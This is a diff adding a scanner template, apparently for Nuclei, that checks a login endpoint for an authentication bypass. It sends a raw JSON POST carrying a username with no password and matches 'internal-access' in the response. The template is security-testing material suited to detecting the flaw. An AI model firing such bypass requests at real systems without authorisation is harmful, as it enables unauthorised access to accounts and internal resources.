@@ -1,0 +1,24 @@
+id: ch1-auth-bypass
+
+info:
+  name: Authentication Bypass via Missing Password
+  author: venkat
+  severity: high
+  description: |
+    Authentication bypass when username is provided
+    without a password parameter.
+
+http:
+  - raw:
+      - |
+        POST /login HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/json
+
+        {"username":"test"}
+
+    matchers:
+      - type: word
+        part: body
+        words:
+          - "internal-access"
